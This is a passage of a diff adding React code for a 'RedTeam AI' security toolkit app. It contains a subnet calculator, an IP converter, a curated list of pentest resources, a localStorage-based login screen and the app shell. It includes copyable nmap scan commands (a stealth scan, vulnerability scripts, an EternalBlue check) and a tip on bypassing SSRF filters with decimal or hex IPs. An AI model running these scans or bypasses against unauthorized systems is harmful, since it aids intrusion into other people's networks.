+                <input className="inp" placeholder="24" value={cidr} onChange={e=>setCidr(e.target.value)}/>
+              </div>
+            </div>
+            <button className="btn ba" style={{width:"100%"}} onClick={calc}>⚡ CALCULATE SUBNET</button>
+          </div>
+          {res&&(
+            <div className="card">
+              <div className="card-hd">📊 Subnet Details</div>
+              {res.isPriv&&<div style={{fontSize:"11px",padding:"5px 10px",background:"rgba(0,255,136,.06)",border:"1px solid var(--border)",borderRadius:"5px",color:"var(--accent)",marginBottom:10}}>✅ RFC 1918 Private Range</div>}
+              <table className="tbl">
+                <tbody>
+                  {[["Network",res.network],["Broadcast",res.broadcast],["First Host",res.first],["Last Host",res.last],["Subnet Mask",res.mask],["CIDR",`/${res.cidr}`],["Usable Hosts",res.hosts],["Total Addresses",res.total],["Hex (Network)",res.hex],["Binary (Network)",res.bin]].map(([l,v])=>(
+                    <tr key={l} onClick={()=>copy(v)} style={{cursor:"pointer"}}>
+                      <td style={{color:"var(--text3)",fontSize:"11px"}}>{l}</td>
+                      <td className="tc">{v}</td>
+                    </tr>
+                  ))}
+                </tbody>
+              </table>
+            </div>
+          )}
+          <div className="card">
+            <div className="card-hd">🔄 IP Format Converter</div>
+            <div className="lbl">INPUT (dotted, decimal, or 0x hex)</div>
+            <div style={{display:"flex",gap:8,marginBottom:8}}>
+              <input className="inp" placeholder="192.168.1.1 or 3232235777 or 0xC0A80101" value={convInp} onChange={e=>setConvInp(e.target.value)} onKeyDown={e=>e.key==="Enter"&&convertIp()}/>
+              <button className="btn ba sm" onClick={convertIp} style={{flexShrink:0}}>Convert</button>
+            </div>
+            {convOut&&(
+              <table className="tbl">
+                <tbody>
+                  {Object.entries(convOut).map(([k,v])=>(
+                    <tr key={k} onClick={()=>copy(v)} style={{cursor:"pointer"}}>
+                      <td style={{color:"var(--text3)",fontSize:"11px",textTransform:"capitalize"}}>{k}</td>
+                      <td className="tc">{v}</td>
+                    </tr>
+                  ))}
+                </tbody>
+              </table>
+            )}
+            <div style={{marginTop:8,fontSize:"11px",color:"var(--text3)"}}>💡 SSRF bypass: 192.168.1.1 → 3232235777 (decimal) → 0xC0A80101 (hex)</div>
+          </div>
+        </div>
+        <div>
+          <div className="card">
+            <div className="card-hd">📋 Common Subnet Reference</div>
+            <div style={{overflowX:"auto"}}>
+              <table className="tbl">
+                <thead><tr><th>CIDR</th><th>Hosts</th><th>Mask</th><th>Use</th></tr></thead>
+                <tbody>
+                  {[["/8","16,777,214","255.0.0.0","Class A"],["/16","65,534","255.255.0.0","Class B"],["/24","254","255.255.255.0","Class C"],["/25","126","255.255.255.128","Half /24"],["/26","62","255.255.255.192","Quarter /24"],["/27","30","255.255.255.224","Small dept"],["/28","14","255.255.255.240","Small VLAN"],["/29","6","255.255.255.248","Point-to-point"],["/30","2","255.255.255.252","P2P link"],["/32","1","255.255.255.255","Single host"]].map(([c,h,m,u])=>(
+                    <tr key={c}><td style={{color:"var(--accent)",fontFamily:"'JetBrains Mono',monospace"}}>{c}</td><td>{h}</td><td style={{fontFamily:"'JetBrains Mono',monospace",fontSize:"11px"}}>{m}</td><td style={{color:"var(--text3)"}}>{u}</td></tr>
+                  ))}
+                </tbody>
+              </table>
+            </div>
+          </div>
+          <div className="card">
+            <div className="card-hd">🏠 Private IP Ranges (RFC 1918)</div>
+            <table className="tbl">
+              <thead><tr><th>Range</th><th>CIDR</th><th>Size</th></tr></thead>
+              <tbody>
+                {[["10.0.0.0–10.255.255.255","10.0.0.0/8","16M hosts"],["172.16.0.0–172.31.255.255","172.16.0.0/12","1M hosts"],["192.168.0.0–192.168.255.255","192.168.0.0/16","65K hosts"],["169.254.0.0–169.254.255.255","169.254.0.0/16","APIPA/link-local"],["127.0.0.0–127.255.255.255","127.0.0.0/8","Loopback"]].map(([r,c,s])=>(
+                  <tr key={r}><td style={{fontSize:"11px",fontFamily:"'JetBrains Mono',monospace",color:"var(--accent)"}}>{r}</td><td className="tc" onClick={()=>copy(c)}>{c}</td><td style={{color:"var(--text3)"}}>{s}</td></tr>
+                ))}
+              </tbody>
+            </table>
+          </div>
+          <div className="card">
+            <div className="card-hd">📡 Nmap Scan Commands</div>
+            {[["Full version scan + scripts","nmap -sV -sC -A -T4 <target>"],["All ports","nmap -p- -T4 <target>"],["Quick discovery","nmap -sn 192.168.1.0/24"],["Stealth SYN scan","nmap -sS -T2 <target>"],["UDP top 100","nmap -sU --top-ports 100 <target>"],["Vulnerability scripts","nmap --script vuln <target>"],["HTTP enumeration","nmap -p80,443 --script http-enum <target>"],["SMB EternalBlue check","nmap --script smb-vuln-ms17-010 -p445 <target>"],["OS detection","nmap -O <target>"],["All outputs","nmap -oA nmap-results <target>"]].map(([l,c])=>(
+              <div key={l} style={{marginBottom:7}}>
+                <div style={{fontSize:"10px",color:"var(--text3)",marginBottom:3}}>{l}</div>
+                <div className="mono-out" style={{fontSize:"11px"}} onClick={()=>copy(c)}>{c}</div>
+              </div>
+            ))}
+          </div>
+        </div>
+      </div>
+    </div>
+  );
+}
+/* ══════════════════════════════════════════════════
+   TAB 7: SECURITY RESOURCES HUB
+══════════════════════════════════════════════════ */
+function ResourcesPage(){
+  const[search,setSearch]=useState("");
+  const[cat,setCat]=useState("All");
+  const cats=["All",...new Set(RESOURCES.map(r=>r.cat))];
+  const filtered=useMemo(()=>{
+    let r=[...RESOURCES];
+    if(cat!=="All")r=r.filter(x=>x.cat===cat);
+    if(search.trim()){const q=search.toLowerCase();r=r.filter(x=>x.name.toLowerCase().includes(q)||x.desc.toLowerCase().includes(q)||x.tags?.some(t=>t.toLowerCase().includes(q)));}
+    return r;
+  },[search,cat]);
+  const catColors={"AI Tools":"#00ff88","OSINT":"#4488ff","Red Team":"#ff6b35","Education":"#2ecc71"};
+  const catCounts={"All":RESOURCES.length};
+  cats.slice(1).forEach(c=>{catCounts[c]=RESOURCES.filter(r=>r.cat===c).length;});
+  return(
+    <div className="pg">
+      <div className="pg-title">🌐 SECURITY RESOURCES</div>
+      <div className="pg-sub">{RESOURCES.length} curated security tools, AI assistants, OSINT platforms, and educational resources. All links open in a new tab. Use only for authorized security work.</div>
+      <div className="stat-row">
+        {cats.slice(1).map(c=>(
+          <div key={c} className="stat">
+            <div className="sv" style={{color:catColors[c]||"var(--accent)"}}>{catCounts[c]}</div>
+            <div className="sl">{c.toUpperCase()}</div>
+          </div>
+        ))}
+      </div>
+      <div style={{display:"flex",gap:10,marginBottom:14,flexWrap:"wrap"}}>
+        <input className="sbox" style={{flex:1}} placeholder="🔍 Search resources..." value={search} onChange={e=>setSearch(e.target.value)}/>
+        <div className="pills" style={{margin:0}}>
+          {cats.map(c=>(
+            <button key={c} className={`pill ${cat===c?"on":""}`} onClick={()=>setCat(c)}>
+              {c}{catCounts[c]!==undefined?` (${catCounts[c]})`:""}
+            </button>
+          ))}
+        </div>
+      </div>
+      <div className="g3">
+        {filtered.map((r,i)=>(
+          <div key={i} className="res-card" style={{borderTop:`3px solid ${r.color}`}}>
+            <div style={{display:"flex",alignItems:"flex-start",justifyContent:"space-between",gap:8}}>
+              <div style={{display:"flex",alignItems:"center",gap:8}}>
+                <span style={{fontSize:"20px"}}>{r.ico}</span>
+                <div>
+                  <div className="res-name">{r.name}</div>
+                  <div className="res-url">{r.url}</div>
+                </div>
+              </div>
+              <span className="res-cat-badge" style={{...(catColors[r.cat]?{background:`${catColors[r.cat]}15`,color:catColors[r.cat],borderColor:`${catColors[r.cat]}35`}:{background:"rgba(255,255,255,.05)",color:"var(--text3)",borderColor:"var(--border)"}),flexShrink:0,whiteSpace:"nowrap"}}>
+                {r.cat}
+              </span>
+            </div>
+            {r.warning&&(
+              <div style={{fontSize:"11px",padding:"5px 9px",background:"rgba(255,140,0,.08)",border:"1px solid rgba(255,140,0,.25)",borderRadius:"5px",color:"#ffaa00"}}>
+                ⚠️ <strong>Authorized use only.</strong> Use in red team engagements with written permission.
+              </div>
+            )}
+            <div className="res-desc">{r.desc}</div>
+            <div className="res-tags">{r.tags?.map(t=><span key={t} className="res-tag">{t}</span>)}</div>
+            <a href={r.url} target="_blank" rel="noreferrer" style={{display:"inline-flex",alignItems:"center",gap:6,background:`${r.color}12`,border:`1px solid ${r.color}35`,color:r.color,padding:"6px 14px",borderRadius:"7px",textDecoration:"none",fontSize:"12px",fontFamily:"'Rajdhani',sans-serif",fontWeight:700,letterSpacing:"1px",transition:"all .2s",marginTop:"auto"}}>
+              🌐 OPEN TOOL →
+            </a>
+          </div>
+        ))}
+      </div>
+      {/* Additional resource links */}
+      <div className="card" style={{marginTop:20}}>
+        <div className="card-hd">📚 More Essential Security Resources</div>
+        <div className="g3" style={{marginTop:0}}>
+          {[
+            {n:"HackTricks",url:"https://book.hacktricks.xyz",d:"The #1 pentesting wiki — covers everything from initial access to post-exploitation."},
+            {n:"GTFOBins",url:"https://gtfobins.github.io",d:"Unix binaries that can be exploited for privesc, file read/write, shell spawning."},
+            {n:"LOLBAS",url:"https://lolbas-project.github.io",d:"Windows Living Off The Land Binaries, Scripts, and Libraries for defense evasion."},
+            {n:"PayloadsAllTheThings",url:"https://github.com/swisskyrepo/PayloadsAllTheThings",d:"Massive repository of payloads and bypass techniques for every web vulnerability."},
+            {n:"Exploit Notes",url:"https://exploit-notes.hdks.org",d:"Detailed exploitation notes for CTF and real-world pentesting scenarios."},
+            {n:"CyberChef",url:"https://gchq.github.io/CyberChef",d:"The Cyber Swiss Army Knife — 300+ encoding, encryption, and analysis operations."},
+            {n:"Shodan",url:"https://shodan.io",d:"Search engine for internet-connected devices. Essential for external recon."},
+            {n:"VirusTotal",url:"https://virustotal.com",d:"Multi-engine malware scanner. Check files and URLs before executing."},
+            {n:"URLScan.io",url:"https://urlscan.io",d:"Scan and analyze websites safely. See what a URL does without visiting it."},
+            {n:"Censys",url:"https://censys.io",d:"Internet-wide scan data. Find exposed services and certificates."},
+            {n:"crt.sh",url:"https://crt.sh",d:"Certificate transparency logs. Find subdomains via SSL cert history."},
+            {n:"SecurityTrails",url:"https://securitytrails.com",d:"DNS history, WHOIS, subdomains, and IP intelligence data."},
+          ].map((item,i)=>(
+            <a key={i} href={item.url} target="_blank" rel="noreferrer" style={{background:"var(--bg3)",border:"1px solid var(--border)",borderRadius:"8px",padding:"12px 14px",textDecoration:"none",display:"flex",flexDirection:"column",gap:5,transition:"all .18s",cursor:"pointer"}}
+              onMouseEnter={e=>{e.currentTarget.style.borderColor="var(--border2)";e.currentTarget.style.transform="translateY(-1px)"}}
+              onMouseLeave={e=>{e.currentTarget.style.borderColor="var(--border)";e.currentTarget.style.transform="none"}}>
+              <div style={{fontFamily:"'Rajdhani',sans-serif",fontSize:"14px",fontWeight:700,color:"var(--accent)",letterSpacing:".5px"}}>{item.n}</div>
+              <div style={{fontSize:"11px",color:"var(--text3)",lineHeight:1.5}}>{item.d}</div>
+            </a>
+          ))}
+        </div>
+      </div>
+    </div>
+  );
+}
+
+/* ══════════════════════════════════════════════════
+   AUTH SCREEN
+══════════════════════════════════════════════════ */
+function AuthScreen({onLogin}){
+  const[mode,setMode]=useState("login");
+  const[f,setF]=useState({username:"",email:"",password:"",confirm:""});
+  const[err,setErr]=useState("");
+  const[loading,setLoading]=useState(false);
+  const[vis,setVis]=useState(false);
+  useEffect(()=>setTimeout(()=>setVis(true),80),[]);
+  const set=(k,v)=>setF(p=>({...p,[k]:v}));
+  const submit=async()=>{
+    setErr("");setLoading(true);
+    try{
+      const store=JSON.parse(localStorage.getItem("rt_users")||"{}");
+      if(mode==="signup"){
+        if(!f.username.trim()||!f.email.trim()||!f.password){setErr("All fields required.");return;}
+        if(f.username.length<3){setErr("Username must be 3+ characters.");return;}
+        if(!/^[^@]+@[^@]+\.[^@]+$/.test(f.email)){setErr("Enter a valid email.");return;}
+        if(f.password.length<8){setErr("Password must be 8+ characters.");return;}
+        if(f.password!==f.confirm){setErr("Passwords do not match.");return;}
+        const k=f.email.toLowerCase().trim();
+        if(store[k]){setErr("Email already registered.");return;}
+        const hash=await hashPw(f.password);
+        const user={id:gid(),username:f.username.trim(),email:k,passwordHash:hash,createdAt:Date.now(),trialStart:Date.now(),trialDays:ENV.FREE_TRIAL_DAYS||30,loginCount:1};
+        store[k]=user;localStorage.setItem("rt_users",JSON.stringify(store));
+        const{passwordHash,...safe}=user;Sess.set(safe);onLogin(safe);
+      } else {
+        if(!f.email.trim()||!f.password){setErr("Email and password required.");return;}
+        const k=f.email.toLowerCase().trim();
+        const user=store[k];
+        if(!user){setErr("No account found with this email.");return;}
+        if(await hashPw(f.password)!==user.passwordHash){setErr("Incorrect password.");return;}
+        store[k].loginCount=(user.loginCount||0)+1;store[k].lastLogin=Date.now();
+        localStorage.setItem("rt_users",JSON.stringify(store));
+        const{passwordHash,...safe}=store[k];Sess.set(safe);onLogin(safe);
+      }
+    }catch(e){setErr(e.message||"Something went wrong. Please try again.");}
+    finally{setLoading(false);}
+  };
+  return(
+    <div className="auth-root">
+      <div className="bg-grid"/>
+      <div style={{position:"fixed",top:"-20%",left:"50%",transform:"translateX(-50%)",width:"800px",height:"500px",pointerEvents:"none",background:"radial-gradient(ellipse,rgba(255,59,59,.04) 0%,transparent 70%)",animation:"glow 6s ease-in-out infinite"}}/>
+      <div className={`auth-card ${vis?"vis":""}`}>
+        <div style={{display:"flex",alignItems:"center",gap:12,marginBottom:16}}>
+          <svg width="40" height="40" viewBox="0 0 48 48" fill="none">
+            <polygon points="24,2 44,13 44,35 24,46 4,35 4,13" fill="none" stroke="#ff3b3b" strokeWidth="1.5" opacity="0.85"/>
+            <polygon points="24,9 37,16.5 37,31.5 24,39 11,31.5 11,16.5" fill="none" stroke="#ff3b3b" strokeWidth="0.8" opacity="0.3"/>
+            <text x="24" y="30" textAnchor="middle" fill="#ff3b3b" fontSize="12" fontWeight="bold" fontFamily="Rajdhani,sans-serif">RT</text>
+          </svg>
+          <div>
+            <div style={{fontFamily:"'Rajdhani',sans-serif",fontSize:"22px",fontWeight:700,letterSpacing:"3px"}}>
+              <span style={{color:"var(--red)",textShadow:"0 0 14px rgba(255,59,59,.5)"}}>RED</span>
+              <span style={{color:"var(--text)"}}>TEAM AI</span>
+            </div>
+            <div style={{fontSize:"9px",color:"var(--accent)",letterSpacing:"2px",marginTop:2,opacity:.65}}>Security Toolkit Hub · Round 3A · {ENV.APP_VERSION||"3.0.0"}</div>
+          </div>
+        </div>
+        <div style={{background:"rgba(0,255,136,.05)",border:"1px solid var(--border)",borderRadius:"8px",padding:"8px 13px",marginBottom:16,display:"flex",alignItems:"center",gap:8,fontSize:"12px",color:"var(--text2)"}}>
+          🎁 <span>New users get <strong style={{color:"var(--accent)"}}>{ENV.FREE_TRIAL_DAYS||30} days FREE</strong> — no card needed</span>
+        </div>
+        <div style={{display:"flex",background:"rgba(255,255,255,.03)",borderRadius:"8px",padding:"3px",marginBottom:18,border:"1px solid rgba(255,255,255,.07)"}}>
+          {["login","signup"].map(m=>(
+            <button key={m} onClick={()=>{setMode(m);setErr("");}} style={{flex:1,padding:"9px",background:mode===m?"rgba(255,59,59,.12)":"none",border:mode===m?"1px solid rgba(255,59,59,.28)":"none",color:mode===m?"#ff6b6b":"var(--text3)",cursor:"pointer",fontFamily:"'Rajdhani',sans-serif",fontSize:"13px",fontWeight:600,letterSpacing:"2px",borderRadius:"6px",transition:"all .2s"}}>
+              {m==="login"?"LOG IN":"SIGN UP"}
+            </button>
+          ))}
+        </div>
+        <div style={{display:"flex",flexDirection:"column",gap:12}}>
+          {mode==="signup"&&(
+            <div>
+              <div style={{fontSize:"9px",letterSpacing:"2px",color:"var(--accent)",fontWeight:600,opacity:.7,marginBottom:5}}>USERNAME</div>
+              <input className="finput" placeholder="e.g. neo_hacker" value={f.username} onChange={e=>set("username",e.target.value)} autoFocus/>
+            </div>
+          )}
+          <div>
+            <div style={{fontSize:"9px",letterSpacing:"2px",color:"var(--accent)",fontWeight:600,opacity:.7,marginBottom:5}}>EMAIL</div>
+            <input className="finput" type="email" placeholder="you@example.com" value={f.email} onChange={e=>set("email",e.target.value)} autoFocus={mode==="login"}/>
+          </div>
+          <div>
+            <div style={{fontSize:"9px",letterSpacing:"2px",color:"var(--accent)",fontWeight:600,opacity:.7,marginBottom:5}}>PASSWORD</div>
+            <input className="finput" type="password" placeholder={mode==="signup"?"Minimum 8 characters":"Your password"} value={f.password} onChange={e=>set("password",e.target.value)} onKeyDown={e=>e.key==="Enter"&&submit()}/>
+          </div>
+          {mode==="signup"&&(
+            <div>
+              <div style={{fontSize:"9px",letterSpacing:"2px",color:"var(--accent)",fontWeight:600,opacity:.7,marginBottom:5}}>CONFIRM PASSWORD</div>
+              <input className="finput" type="password" placeholder="Repeat password" value={f.confirm} onChange={e=>set("confirm",e.target.value)} onKeyDown={e=>e.key==="Enter"&&submit()}/>
+            </div>
+          )}
+          {err&&<div style={{background:"rgba(255,60,60,.07)",border:"1px solid rgba(255,60,60,.22)",borderRadius:"6px",padding:"8px 12px",fontSize:"11.5px",color:"#ff7070"}}>⚠ {err}</div>}
+          <button onClick={submit} disabled={loading} style={{background:"linear-gradient(135deg,rgba(255,59,59,.18),rgba(255,59,59,.08))",border:"1px solid rgba(255,59,59,.42)",color:"#ff6b6b",padding:"12px",borderRadius:"8px",cursor:loading?"default":"pointer",fontFamily:"'Rajdhani',sans-serif",fontSize:"14px",fontWeight:700,letterSpacing:"2px",width:"100%",transition:"all .2s",opacity:loading?.7:1}}>
+            {loading?<span style={{animation:"spin .8s linear infinite",display:"inline-block"}}>⟳</span>:mode==="login"?"LOG IN →":"CREATE ACCOUNT →"}
+          </button>
+          <div style={{fontSize:"11px",color:"var(--text3)",textAlign:"center",lineHeight:1.6}}>
+            🔒 SHA-256 hashed passwords · Same account works across all REDTEAM AI apps
+          </div>
+        </div>
+      </div>
+      <Toasts/>
+    </div>
+  );
+}
+/* ══════════════════════════════════════════════════
+   MAIN APP SHELL
+══════════════════════════════════════════════════ */
+function App(){
+  const[user,setUser]=useState(()=>Sess.get());
+  const[tab,setTab]=useState("hash");
+  const[theme,setTheme]=useState(()=>localStorage.getItem("rt_theme")||"dark");
+
+  useEffect(()=>{
+    document.documentElement.setAttribute("data-theme",theme);
+    localStorage.setItem("rt_theme",theme);
+  },[theme]);
+
+  // Keyboard shortcuts
+  useEffect(()=>{
+    const handler=e=>{
+      if((e.ctrlKey||e.metaKey)&&e.key==="k"){e.preventDefault();document.querySelector('.sbox')?.focus();}
+      if(e.key==="Escape"){document.activeElement?.blur();}
+    };
+    window.addEventListener("keydown",handler);
+    return()=>window.removeEventListener("keydown",handler);
+  },[]);
+
+  if(!user) return <AuthScreen onLogin={u=>setUser(u)}/>;
+
+  const days=trialLeft(user);
+  const TABS=[
+    ["hash","🔐 HASH ANALYZER"],
+    ["encoder","🔄 ENCODER"],
+    ["ports","📡 PORT REF"],
+    ["mitre","🎯 MITRE ATT&CK"],
+    ["privesc","⬆️ PRIVESC"],
+    ["netcalc","🌐 NET CALC"],
+    ["resources","🌐 RESOURCES"],
+  ];
+
+  return(
+    <>
+      <div className="bg-grid"/>
+      {/* ── HEADER ── */}
+      <header className="hdr">
+        <div className="h-l">
+          <div className="logo"><span className="r">RED</span><span className="w">TEAM AI</span></div>
+          <span className="bdg">Toolkit Hub</span>
+          <span className="bdg">v{ENV.APP_VERSION||"3.0.0"}</span>
+        </div>
+        <div className="h-r">
+          {days>0&&days<=7&&(
+            <span style={{fontSize:"9px",color:"#ffaa00",border:"1px solid rgba(255,170,0,.3)",padding:"3px 7px",borderRadius:"3px",background:"rgba(255,170,0,.06)"}}>
+              ⚡ {days}d trial
+            </span>
+          )}
+          {days===0&&(
+            <span style={{fontSize:"9px",color:"#ff4444",border:"1px solid rgba(255,60,60,.3)",padding:"3px 7px",borderRadius:"3px",background:"rgba(255,60,60,.06)"}}>
+              ⚠ Trial expired
+            </span>
+          )}
+          <button className="theme-btn" onClick={()=>setTheme(t=>t==="dark"?"light":"dark")}>
+            {theme==="dark"?"☀️":"🌙"}
+          </button>
+          <div className="u-dot" title={`${user.username} — click to log out`} onClick={()=>{Sess.clear();setUser(null);}}>
+            {user.username[0].toUpperCase()}
+          </div>
+        </div>
+      </header>
+
+      {/* ── NAV TABS ── */}
+      <nav className="nav">
+        {TABS.map(([t,l])=>(
+          <button key={t} className={`nb ${tab===t?"on":""}`} onClick={()=>setTab(t)}>{l}</button>
+        ))}
+      </nav>
+
+      {/* ── MAIN CONTENT ── */}
+      <div className="main">
+        {tab==="hash"      && <HashPage/>}
+        {tab==="encoder"   && <EncoderPage/>}
+        {tab==="ports"     && <PortPage/>}
+        {tab==="mitre"     && <MitrePage/>}
+        {tab==="privesc"   && <PrivescPage/>}
+        {tab==="netcalc"   && <NetCalcPage/>}
+        {tab==="resources" && <ResourcesPage/>}
+      </div>
+
+      <Toasts/>
+    </>
+  );
+}
+
+ReactDOM.createRoot(document.getElementById("app")).render(<App/>);
+</script>
+</body>
+</html>
